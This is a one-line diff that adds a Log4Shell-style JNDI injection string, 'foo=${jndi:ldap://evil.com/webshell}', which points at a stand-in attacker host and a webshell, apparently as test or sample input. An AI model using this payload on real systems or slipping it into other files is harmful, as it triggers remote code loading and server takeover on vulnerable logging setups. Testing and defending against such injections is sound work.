@@ -1,0 +1,1 @@
+foo=${jndi:ldap://evil.com/webshell}
